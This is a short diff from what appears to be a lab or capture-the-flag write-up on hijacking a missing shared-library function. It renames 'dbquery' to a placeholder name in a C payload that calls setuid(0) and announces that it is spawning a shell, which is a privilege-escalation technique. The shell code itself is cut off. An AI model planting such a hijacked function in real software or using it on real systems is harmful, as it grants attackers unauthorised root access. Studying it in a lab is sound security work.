@@ -40,7 +40,7 @@ We noticed that the dbquery function is missing, next, we write the following as
 #include<stdlib.h>
 #include<unistd.h>
 
-void dbquery() {
+void replace_with_function_to_be_hijacked() {
     printf("Injection Incoming\n");
     setuid(0);
     printf("Spawning Shell...\n");
